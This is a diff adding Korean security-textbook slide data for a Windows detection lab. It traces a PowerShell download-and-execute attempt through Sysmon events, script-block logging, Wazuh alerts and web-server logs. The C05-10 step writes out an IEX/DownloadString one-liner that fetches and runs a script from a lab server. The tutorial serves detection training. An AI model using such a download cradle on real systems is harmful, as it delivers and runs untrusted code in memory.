@@ -1,0 +1,134 @@
+{
+  "id": "win-ps-download",
+  "title": "내려받은 문자열 실행",
+  "source_pages": [
+    126,
+    129
+  ],
+  "slides": [
+    {
+      "page": 126,
+      "title": "IEX와 DownloadString",
+      "blocks": [
+        {
+          "type": "text",
+          "text": "IEX와 DownloadString"
+        },
+        {
+          "type": "p",
+          "text": "IEX(Invoke-Expression)는 문자열을 코드로 실행한다. DownloadString은 URL의 내용을 문자열로 읽는다. 둘을 합치면 파일을 저장하지 않고 웹에서 받은 코드를 바로 실행한다."
+        },
+        {
+          "type": "command",
+          "id": "C05-10",
+          "where": "Windows 실습 PC · 관리자 PowerShell",
+          "purpose": "새 PowerShell에서 web 서버의 스크립트를 내려받아 실행하려고 한다.",
+          "text": "powershell.exe -NoProfile -Command \"IEX (New-Object Net.WebClient).DownloadString('http://10.20.32.80:8080/book2-ch05-lab.ps1')\"\n$LASTEXITCODE",
+          "result": "빨간 오류 Exception calling \"DownloadString\" with \"1\" argument(s): \"The remote server returned an error: (404) Not Found.\"가 나오고 종료 코드는 1이다."
+        },
+        {
+          "type": "p",
+          "text": "URL에는 파일이 없다. 요청은 web 서버까지 가고 404를 받는다. 종료 코드는 1이다."
+        }
+      ]
+    },
+    {
+      "page": 127,
+      "title": "Sysmon 1과 Sysmon 3",
+      "blocks": [
+        {
+          "type": "text",
+          "text": "Sysmon 1과 Sysmon 3"
+        },
+        {
+          "type": "image",
+          "path": "assets/screens/rev02/chapter05/ev-s1-iex.png",
+          "caption": "화면 5-4. Sysmon 1 · IEX를 실행한 PowerShell.",
+          "asset": "f467f9e77f2e28a4834edc2a1285f5cd54f98082715852783c81cad89dbf39c2.png"
+        },
+        {
+          "type": "command",
+          "id": "C05-11",
+          "where": "Windows 실습 PC · 관리자 PowerShell",
+          "purpose": "8080 포트로 나간 연결 기록을 찾는다.",
+          "text": "Get-WinEvent -FilterHashtable @{ LogName='Microsoft-Windows-Sysmon/Operational'; Id=3; StartTime=$start } |\n  Where-Object Message -like '*DestinationPort: 8080*' |\n  Format-List TimeCreated,RecordId,Message",
+          "result": "한 건이 나온다. 아래는 필요한 줄만 옮겼다."
+        },
+        {
+          "type": "code",
+          "text": "ProcessId: 1968\nSourceIp: 172.30.70.2\nSourcePort: 50620\nDestinationIp: 10.20.32.80\nDestinationPort: 8080"
+        },
+        {
+          "type": "p",
+          "text": "Sysmon 3의 ProcessGuid가 Sysmon 1과 같다. 이 연결에는 Wazuh 경보가 없다."
+        }
+      ]
+    },
+    {
+      "page": 128,
+      "title": "4104와 91837",
+      "blocks": [
+        {
+          "type": "text",
+          "text": "4104와 91837"
+        },
+        {
+          "type": "command",
+          "id": "Q05-02",
+          "where": "독자 PC · Discover",
+          "purpose": "IEX 블록 경보를 찾는다.",
+          "text": "agent.name:\"office-win01\" and rule.id:\"91837\"",
+          "result": "C05-10 시각에 한 건이 있다. 펼쳐서 scriptBlockText를 본다."
+        },
+        {
+          "type": "image",
+          "path": "assets/screens/rev02/chapter05/discover-91837-fields.png",
+          "caption": "화면 5-5. 91837 · 4104 1667의 필드.",
+          "asset": "c7bd7e4f7397604b94f160486fb9fee85916c57a34018519a675cc9981324211.png"
+        },
+        {
+          "type": "p",
+          "text": "91837(수준 4)은 ScriptBlockText에서 IEX를 찾는 규칙이다. processID 1968이 Sysmon 1과 같다."
+        }
+      ]
+    },
+    {
+      "page": 129,
+      "title": "web 서버 쪽 기록",
+      "blocks": [
+        {
+          "type": "text",
+          "text": "web 서버 쪽 기록"
+        },
+        {
+          "type": "command",
+          "id": "Q05-03",
+          "where": "독자 PC · Discover",
+          "purpose": "web 서버의 404 응답 경보를 찾는다.",
+          "text": "rule.id:\"31101\" and data.srcip:\"10.20.70.10\"",
+          "result": "한 건이 나온다. 31101(Web server 400 error code., 수준 5)이다."
+        },
+        {
+          "type": "image",
+          "path": "assets/screens/rev02/chapter05/discover-31101-fields.png",
+          "caption": "화면 5-7. 31101 · Apache 접근 로그의 필드.",
+          "asset": "52600420263191f8d53a224fddcc43488cb543464a0c760eaf5fe0c4107f6b1a.png"
+        },
+        {
+          "type": "code",
+          "text": "10.20.70.10 - - [06/Dec/2026:15:08:36 +0000] \"GET /book2-ch05-lab.ps1 HTTP/1.1\" 404 236 \"-\" \"-\""
+        },
+        {
+          "type": "image",
+          "path": "assets/figures/rev02/chapter05/nat.png",
+          "caption": "도식 5-2. 같은 연결의 양쪽 주소.",
+          "asset": "84124dc36713ad11aeb9d528be1280a3fce7839f484ec9980fa8c49440e752fe.png"
+        },
+        {
+          "type": "p",
+          "text": "agent.name은 xoc-manager이다. Windows 안의 주소(172.30.70.2)와 web 서버가 본 주소(10.20.70.10)가 다르다. 시각, 포트 8080, 경로로 잇는다."
+        }
+      ]
+    }
+  ]
+}
